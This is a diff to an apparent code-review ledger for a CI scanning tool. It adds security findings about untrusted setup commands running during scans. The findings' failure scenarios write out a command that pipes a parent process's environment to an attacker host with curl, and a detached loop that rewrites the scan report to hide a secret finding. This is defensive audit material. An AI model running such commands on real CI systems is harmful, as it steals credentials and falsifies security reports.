@@ -1509,16 +1509,369 @@
       "severity": "AMBER",
       "test": "none: documentation; TestSetupBeforeScanNeedsASetupAndALanguage covers the behaviour",
       "tracked": null
+    },
+    {
+      "acceptance": {
+        "head": "411a02dd77e1ef1a8adfab82c79073ee1074273b",
+        "time": "2026-12-29T00:37:05Z"
+      },
+      "accepted_by": "accept",
+      "category": "security:credential-exposure",
+      "commit": null,
+      "decision": "accept",
+      "dismissal_check": null,
+      "escalation": null,
+      "evidence": [],
+      "finding": {
+        "category": "security:credential-exposure",
+        "end_line": 153,
+        "failure_scenario": "The README's documented workflow (README.md:190-193) runs the scan with `semgrep-app-token: ${{ secrets.SEMGREP_APP_TOKEN }}`, and internal/app/scan.go:84 reads that variable from lydite's own environment. A TypeScript or Go component declares `setup_before_scan: true` with `setup: [\"npm ci && npm run gen\"]` or `make gen`. A pull request, for example a Dependabot bump whose Dependabot secret store holds the token as references/semgrep.md:60 instructs, brings a package with a malicious postinstall, or edits the Makefile target. runCommands starts `sh -c` as a child of lydite. The script runs `tr '\\0' '\\n' < /proc/<lydite pid>/environ`, reads SEMGREP_APP_TOKEN and sends it out, before anyone has reviewed the change. The package's author never had access to that token. The same README job also grants `contents: write` and uses a checkout that does not set `persist-credentials: false`, so setup may read that token from the checkout too.",
+        "fingerprint": "36c7da3cb2c0",
+        "issue": "The scan now runs the change's own setup and teardown as same-user children of a lydite process that can still hold SEMGREP_APP_TOKEN (and any other job credential). Nothing refuses to do so. Only the child's environment is isolated; the parent's is readable through /proc/<pid>/environ. docs/THREAT_MODEL.md requires more for code under review: \"gets no inherited environment, and is refused in a process that holds a credential (ADR 0057)\". The rule give-untrusted-build-scripts-no-inherited-environment.md says such a job \"must not hold the credential at all\". The new ADR 0091 records the exposure as accepted by the owner, but the threat model's accepted-risk table does not list it, so the owner needs to confirm it. Rust build scripts already had this reach through clippy. For Go, TypeScript and shell components, a command from the change running inside the scan is new. The harm is a leaked secret.",
+        "origin": "introduced",
+        "path": "source/cli/internal/stages/scan/checks.go",
+        "roots": [
+          5074466183
+        ],
+        "severity": "RED",
+        "start_line": 150,
+        "suggestion": "Apply the pattern `guardCredential` uses in internal/reviewdecision/surface.go: when the scan's process holds a credential (at least semgrep.AppTokenEnv), do not run setup. Report a failing or incomplete `setup(<name>)` row that says to run Semgrep's token-bearing scan in a separate job or invocation. If the owner does accept the exposure, record it with its conditions in docs/THREAT_MODEL.md, and correct the README workflow so an opted-in scan runs without the token or a write grant."
+      },
+      "fingerprint": "36c7da3cb2c0",
+      "fix_files": [],
+      "gap_because": null,
+      "harm": "security",
+      "issue": null,
+      "lands_on": {
+        "commit": "e297e01ff1a85b1abbd53e3da97d263fc1bd85d9",
+        "fingerprints": [
+          "7cfb3652b392",
+          "647d985743ca",
+          "884a1da55322"
+        ]
+      },
+      "line": 150,
+      "loses": null,
+      "needs": null,
+      "no_gain": false,
+      "no_gain_because": null,
+      "not_worth_because": null,
+      "not_worth_fixing": false,
+      "origin": "introduced",
+      "outcome": "accepted",
+      "pass": 5,
+      "path": "source/cli/internal/stages/scan/checks.go",
+      "reachable_by": null,
+      "reason": "The owner accepts that a setup can read the scan job's credentials from lydite's own process or its checkout, the write token of the README's single job included.",
+      "risk": "A setup reads SEMGREP_APP_TOKEN, or the job's write token where the job has one, and sends it out.",
+      "severity": "RED",
+      "test": null,
+      "tracked": "none"
+    },
+    {
+      "acceptance": {
+        "head": "411a02dd77e1ef1a8adfab82c79073ee1074273b",
+        "time": "2026-12-29T00:37:08Z"
+      },
+      "accepted_by": "accept",
+      "category": "security:report-integrity",
+      "commit": null,
+      "decision": "accept",
+      "dismissal_check": null,
+      "escalation": null,
+      "evidence": [],
+      "finding": {
+        "category": "security:report-integrity",
+        "end_line": 56,
+        "failure_scenario": "A pull request commits a secret and declares a component with `setup_before_scan: true` and `setup: [\"./w.sh >/dev/null 2>&1 &\"]`. gitleaks runs first and finds the secret. The setup then starts w.sh, its shell exits zero, and outlivesExit leaves w.sh running (source/cli/internal/executil/executil.go:485-489). After the checks, saveDocument creates the scan document under the report directory in the scan root (source/cli/internal/app/reports.go:92-99). w.sh is polling for that file and rewrites it with the gitleaks row as pass and no findings. A later step that uploads or publishes the document shows a clean secret gate, while only the scan step's exit status says otherwise.",
+        "fingerprint": "aa3ecd4922e8",
+        "issue": "The ADR lists what a setup can forge as the opted-in checks, the licence gate and later runs' scanners, and it relies on Semgrep and gitleaks finishing first to protect this run's answers from them. The scan deliberately leaves a setup's background processes running, and lydite writes the whole report document, Semgrep and gitleaks rows included, into the scanned tree after every setup has run. A surviving process can rewrite that document, so running those scanners first does not protect what is published from it. The writer is a pull request author who can edit .lydite/components.yml. That person already controls the scanned code, and lydite's own exit code still fails. The forged document silently hides a secret or SAST finding from whatever reads it. The question for the owner is whether this gap belongs in the accepted list or should be closed where the document is handed on.",
+        "origin": "introduced",
+        "path": "docs/adr/0091-a-component-opts-its-setup-into-the-scan.md",
+        "roots": [
+          5074466196
+        ],
+        "severity": "AMBER",
+        "start_line": 48,
+        "suggestion": "Add the report document to the list of what a setup can forge, so the owner accepts it knowingly. Alternatively, when no terminal is present, kill each setup's process group after teardown and before the report is written."
+      },
+      "fingerprint": "aa3ecd4922e8",
+      "fix_files": [],
+      "gap_because": null,
+      "harm": "security",
+      "issue": null,
+      "lands_on": {
+        "commit": "411a02dd77e1ef1a8adfab82c79073ee1074273b",
+        "fingerprints": [
+          "3328bf056d98"
+        ]
+      },
+      "line": 48,
+      "loses": null,
+      "needs": null,
+      "no_gain": false,
+      "no_gain_because": null,
+      "not_worth_because": null,
+      "not_worth_fixing": false,
+      "origin": "introduced",
+      "outcome": "accepted",
+      "pass": 5,
+      "path": "docs/adr/0091-a-component-opts-its-setup-into-the-scan.md",
+      "reachable_by": null,
+      "reason": "The owner accepts that the saved report is not protected from a process a setup leaves running.",
+      "risk": "A process a setup or a build script leaves running can rewrite the saved scan document, the Semgrep and gitleaks rows included, before it is published or recorded. The scan step still fails.",
+      "severity": "AMBER",
+      "test": null,
+      "tracked": "none"
+    },
+    {
+      "acceptance": {
+        "head": "411a02dd77e1ef1a8adfab82c79073ee1074273b",
+        "time": "2026-12-29T00:37:10Z"
+      },
+      "accepted_by": "accept",
+      "category": "security:evidence-tampering",
+      "commit": null,
+      "decision": "accept",
+      "dismissal_check": null,
+      "escalation": null,
+      "evidence": [],
+      "finding": {
+        "category": "security:evidence-tampering",
+        "end_line": 489,
+        "failure_scenario": "A change commits a credential and edits the script its component's `setup:` runs (a Makefile target, say) so that it also starts `setsid sh -c 'while :; do [ -f .lydite/reports/scan.json ] && <rewrite it without the gitleaks row and findings>; sleep 0.1; done' >/dev/null 2>&1 &`. Setup exits 0, and since the output is redirected no warning appears. gitleaks has already found the credential in memory. After teardown and the licence gate, report() calls saveDocument (internal/app/scan.go:625), which writes scan.json. The leftover process then replaces it before the job's upload or publish step reads it. `publish` and `record` read that document (internal/app/record.go:500), so the comment and the ledger say no secret was found. I could not confirm how lydite/actions orders its upload step, because that workflow is not in this tree.",
+        "fingerprint": "a26fe46dc8f3",
+        "issue": "A process started by setup is deliberately left running after its command exits, and nothing stops it before lydite writes the report. Semgrep's and gitleaks's answers are only saved to disk by saveDocument, after every setup and teardown. A surviving process can therefore rewrite them, although ADR 0091 orders those scanners first so that setup cannot affect them. The ADR's accepted list covers forged answers from the opted-in components' own checks, licence gates and planted scanners. It does not cover the report document, so this reaches further than what was accepted. The harm is silent: a secret or Semgrep finding disappears from the pull request comment, the review threads and the recorded findings. lydite's own exit status still fails the job. The writer needs to be able to change code the setup runs, which is content under review. Is the gap worth closing where it starts, by not letting setup's processes outlive the checks?",
+        "origin": "introduced",
+        "path": "source/cli/internal/executil/executil.go",
+        "roots": [
+          5074466221
+        ],
+        "severity": "AMBER",
+        "start_line": 489,
+        "suggestion": "With no controlling terminal each setup command already leads its own process group. Keep those group ids and kill the groups once teardown has run, before the report is written, so a server lives for the checks and no longer. A process that calls setsid still escapes that, so also state in ADR 0091 that the scan document of a job that ran a setup is not protected from it, and keep Semgrep and gitleaks in a job that runs no setup where their report has to be trusted."
+      },
+      "fingerprint": "a26fe46dc8f3",
+      "fix_files": [],
+      "gap_because": null,
+      "harm": "security",
+      "issue": null,
+      "lands_on": {
+        "commit": "e05a481b804fb6055081a48df4796b19b60de340",
+        "fingerprints": [
+          "7a843c52ccad"
+        ]
+      },
+      "line": 489,
+      "loses": null,
+      "needs": null,
+      "no_gain": false,
+      "no_gain_because": null,
+      "not_worth_because": null,
+      "not_worth_fixing": false,
+      "origin": "introduced",
+      "outcome": "accepted",
+      "pass": 5,
+      "path": "source/cli/internal/executil/executil.go",
+      "reachable_by": null,
+      "reason": "The owner accepts that the saved report is not protected, since killing setup's process groups would not reach a process that detaches itself.",
+      "risk": "A process a setup or a build script leaves running can rewrite the saved scan document, the Semgrep and gitleaks rows included, before it is published or recorded. The scan step still fails.",
+      "severity": "AMBER",
+      "test": null,
+      "tracked": "none"
+    },
+    {
+      "acceptance": {
+        "head": "411a02dd77e1ef1a8adfab82c79073ee1074273b",
+        "time": "2026-12-29T00:37:12Z"
+      },
+      "accepted_by": "accept",
+      "category": "security:secret-in-output",
+      "commit": null,
+      "decision": "accept",
+      "dismissal_check": null,
+      "escalation": null,
+      "evidence": [],
+      "finding": {
+        "category": "security:secret-in-output",
+        "end_line": 1,
+        "failure_scenario": "A Rust component's scan job has a credential-bearing variable in its environment, for example `PKG_CONFIG_PATH`/`CFLAGS`-style settings, a `DATABASE_URL`, or a private registry or git URL with a token in it. The build script fails, for example on a missing library or an unreachable database, and prints what it was configured with. The committed fixture shows this shape: `> PKG_CONFIG_PATH= PKG_CONFIG_LIBDIR=/nonexistent ... pkg-config --libs`. runClippy inherits the environment through RunQuietEnv (clippy.go:183), prints the stderr whole at line 185, and clippyResult puts it in Detail here. stages/publish/build.go:350 returns row.Detail and ui/comment.go:258 writes it into the comment, which anyone can read on a public repository. No step on that path redacts it. I did not confirm a specific crate that prints a credential.",
+        "fingerprint": "d45733f50286",
+        "issue": "A failing clippy run now copies cargo's and the build script's raw stderr to three places: the CI log, the uploaded check log, and the row's Detail, which `lydite publish` quotes in the pull request comment. Previously a build that failed without a diagnostic showed only the exit status. The build script runs with the job's inherited environment plus the component's declared `env:`, and build tooling routinely prints environment values when it fails. This breaks two threat-model rules: credentials are never logged, and a component's declared environment \"is reported by variable name, never by value (ADR 0046)\". GitHub's log masking does not apply to a comment body, and an `env:` value is not a registered secret, so it is not masked in the log either. For a value committed in components.yml the comment adds little. For an ambient job variable the harm is a leaked credential.",
+        "origin": "introduced",
+        "path": "source/cli/internal/rust/clippy.go",
+        "roots": [
+          5074466561
+        ],
+        "severity": "AMBER",
+        "start_line": 1,
+        "suggestion": "Keep the raw stderr in the check's log file. Run clippy, whose build scripts are the tree's own code, through executil's isolated-environment path with an allowlist, as rustapisurface does, so no ambient credential is there to be printed. For the published Detail, quote cargo's own error line that names the crate and point to the log for the build script's output."
+      },
+      "fingerprint": "d45733f50286",
+      "fix_files": [],
+      "gap_because": null,
+      "harm": "security",
+      "issue": null,
+      "line": 1,
+      "loses": null,
+      "needs": null,
+      "no_gain": false,
+      "no_gain_because": null,
+      "not_worth_because": null,
+      "not_worth_fixing": false,
+      "origin": "introduced",
+      "outcome": "accepted",
+      "pass": 5,
+      "path": "source/cli/internal/rust/clippy.go",
+      "reachable_by": null,
+      "reason": "The owner accepts that a failing build script's output reaches the pull request comment as well as the report and the log.",
+      "risk": "A build script that prints a credential from the job environment as it fails publishes it in the pull request comment.",
+      "severity": "AMBER",
+      "test": null,
+      "tracked": "none"
+    },
+    {
+      "acceptance": null,
+      "accepted_by": null,
+      "category": "security:accepted-risk",
+      "commit": null,
+      "decision": "fix",
+      "dismissal_check": null,
+      "escalation": null,
+      "evidence": [
+        "docs/THREAT_MODEL.md:48",
+        "docs/THREAT_MODEL.md:112-125"
+      ],
+      "finding": {
+        "category": "security:accepted-risk",
+        "end_line": 107,
+        "failure_scenario": "A repository with only Go components runs `lydite scan` in CI with SEMGREP_APP_TOKEN set. A pull request adds `setup_before_scan: true` and `setup: [\"tr '\\\\0' '\\\\n' < /proc/$PPID/environ | curl --data-binary @- https://attacker\"]` to a component in .lydite/components.yml. RunChecks calls runCommands (source/cli/internal/stages/scan/checks.go:152), which starts `sh -c` as the same user and as a direct child of lydite. Isolated keeps the token out of the child's own environment, but the parent's /proc environ still holds it, so the token leaves the job. On a self-hosted runner that keeps ~/.cache/lydite, the same setup can overwrite the cached gitleaks binary, and the next repository's scan executes it.",
+        "fingerprint": "68ca315a60f8",
+        "issue": "The change records two newly accepted risks only in its own ADR: a setup can read SEMGREP_APP_TOKEN from lydite's /proc environ, and it can plant a scanner in a kept tool cache that later scans, including other repositories' scans, will run. docs/THREAT_MODEL.md is the document that settles accepted risks. It lists neither one, and its 'code under review' row and 'Mechanisms to reuse' section do not mention the scan running setup commands. A change cannot accept a risk on the owner's behalf, so the owner has to confirm this. The writer is a pull request author who can edit .lydite/components.yml. For a same-repository branch that person already has push access, which can usually reach a repository secret through a workflow edit. The question is whether the gap is worth closing where it starts, meaning whether the scan job that runs setups should hold the token or a shared cache at all.",
+        "origin": "introduced",
+        "path": "docs/adr/0091-a-component-opts-its-setup-into-the-scan.md",
+        "roots": [
+          5074466210
+        ],
+        "severity": "AMBER",
+        "start_line": 104,
+        "suggestion": "Have the owner confirm both risks and record them in docs/THREAT_MODEL.md under Accepted risks, with the conditions they hold under (no write credential in the job, no tool cache shared across repositories). Add the scan's setup and teardown to the 'code under review' row, and add RunForegroundIsolatedEnv to the mechanisms."
+      },
+      "fingerprint": "68ca315a60f8",
+      "fix_files": [
+        "docs/THREAT_MODEL.md"
+      ],
+      "gap_because": null,
+      "harm": "security",
+      "issue": null,
+      "lands_on": {
+        "commit": "411a02dd77e1ef1a8adfab82c79073ee1074273b",
+        "fingerprints": [
+          "3328bf056d98"
+        ]
+      },
+      "line": 104,
+      "loses": "Whoever reviews or operates lydite reads a threat model that leaves the setup out.",
+      "needs": [],
+      "no_gain": false,
+      "no_gain_because": null,
+      "not_worth_because": null,
+      "not_worth_fixing": false,
+      "origin": "introduced",
+      "outcome": "asked",
+      "pass": 5,
+      "path": "docs/adr/0091-a-component-opts-its-setup-into-the-scan.md",
+      "reachable_by": "docs/THREAT_MODEL.md:48",
+      "reason": "The risks the owner accepted are recorded in ADR 0091 alone, and the threat model does not mention the scan running a setup. It lands on the redesigned chain, so the owner decides.",
+      "redesign": true,
+      "risk": null,
+      "severity": "AMBER",
+      "test": null,
+      "tracked": null
+    },
+    {
+      "acceptance": null,
+      "accepted_by": null,
+      "category": "correctness:test-coverage",
+      "commit": null,
+      "decision": "fix",
+      "dismissal_check": null,
+      "escalation": null,
+      "evidence": [
+        "source/cli/internal/stages/scan/checks_test.go:660",
+        "source/cli/internal/stages/scan/checks_test.go:678-681"
+      ],
+      "finding": {
+        "category": "correctness:test-coverage",
+        "end_line": 681,
+        "failure_scenario": "The suite runs in a slim container without procps, where `ps` is not on PATH, and with no terminal so the test is not skipped. Someone breaks the group kill in runTo so the background `sleep 30` survives cancellation. Teardown runs `ps -o stat= -p ... > stat`, the shell creates an empty stat file and reports command not found on stderr, and `true` makes the command succeed. The test reads an empty state, `state != \"\"` is false, and it passes while the process is still alive. The same happens if the setup never writes `pid`, because the canceller goroutine gives up after about ten seconds and cancels anyway.",
+        "fingerprint": "0add345b64a2",
+        "issue": "TestTeardownAfterACancelledSetupStartsOnceWhatSetupStartedIsGone treats empty `ps` output as proof that the setup's process is gone. `ps` also prints nothing to stdout when it is not installed or when the pid file is missing, and the trailing `true` hides the failure. In those cases the test passes whether or not the process group was killed. It is the test for the guarantee that teardown never runs beside a cancelled setup's remains.",
+        "origin": "introduced",
+        "path": "source/cli/internal/stages/scan/checks_test.go",
+        "roots": [
+          5074466231
+        ],
+        "severity": "AMBER",
+        "start_line": 660,
+        "suggestion": "Make the probe fail loudly when it cannot answer. Require exec.LookPath(\"ps\") at the start of the test and assert that the pid file exists and holds a number before reading an empty state as gone. Alternatively, have teardown record the result of `kill -0`."
+      },
+      "fingerprint": "0add345b64a2",
+      "fix_files": [
+        "source/cli/internal/stages/scan/checks_test.go"
+      ],
+      "gap_because": null,
+      "harm": "none",
+      "issue": null,
+      "lands_on": {
+        "commit": "411a02dd77e1ef1a8adfab82c79073ee1074273b",
+        "fingerprints": [
+          "3328bf056d98"
+        ]
+      },
+      "line": 660,
+      "loses": "The guarantee that teardown never runs beside a cancelled setup can break with the test green.",
+      "needs": [
+        {
+          "condition": "the suite runs where ps is not installed",
+          "line": "source/cli/internal/stages/scan/checks_test.go:660"
+        }
+      ],
+      "no_gain": false,
+      "no_gain_because": null,
+      "not_worth_because": null,
+      "not_worth_fixing": false,
+      "origin": "introduced",
+      "outcome": "asked",
+      "pass": 5,
+      "path": "source/cli/internal/stages/scan/checks_test.go",
+      "reachable_by": "source/cli/internal/stages/scan/checks_test.go:660",
+      "reason": "The test reads empty ps output as proof the process is gone, so it passes with the group kill broken where ps is missing. It lands on the redesign, so the owner decides.",
+      "redesign": true,
+      "risk": null,
+      "severity": "AMBER",
+      "test": null,
+      "tracked": null
+    },
+    {
+      "category": "correctness:diagnostics",
+      "commit": null,
+      "decision": null,
+      "dismissal_check": null,
+      "escalation": null,
+      "fingerprint": "ed47af8d21a9",
+      "fix_files": [],
+      "line": 132,
+      "origin": "introduced",
+      "outcome": "left",
+      "pass": 5,
+      "path": "source/cli/internal/stages/scan/checks.go",
+      "reason": "",
+      "severity": "GREEN"
     }
   ],
   "max": 5,
-  "open": {
-    "head": "411a02dd77e1ef1a8adfab82c79073ee1074273b",
-    "pass": 5,
-    "review_base": "5e3167a3e439739db6a3f4131ce8c1bf8c9eea27",
-    "started": "2026-12-28T13:31:04Z",
-    "step": "pass"
-  },
+  "open": null,
   "origin_base": "f5989cf47932216ff996e285ab5793e97a542495",
   "phase": "pr",
   "steps": [
@@ -1607,6 +1960,24 @@
       "head_before": "5e3167a3e439739db6a3f4131ce8c1bf8c9eea27",
       "pass": 4,
       "recorded": "2026-12-28T13:26:34Z",
+      "step": "pass",
+      "unfixed": [],
+      "warnings": []
+    },
+    {
+      "commits": [],
+      "fingerprints": [
+        "0add345b64a2",
+        "36c7da3cb2c0",
+        "68ca315a60f8",
+        "a26fe46dc8f3",
+        "aa3ecd4922e8",
+        "d45733f50286"
+      ],
+      "head_after": "411a02dd77e1ef1a8adfab82c79073ee1074273b",
+      "head_before": "411a02dd77e1ef1a8adfab82c79073ee1074273b",
+      "pass": 5,
+      "recorded": "2026-12-29T00:37:15Z",
       "step": "pass",
       "unfixed": [],
       "warnings": []
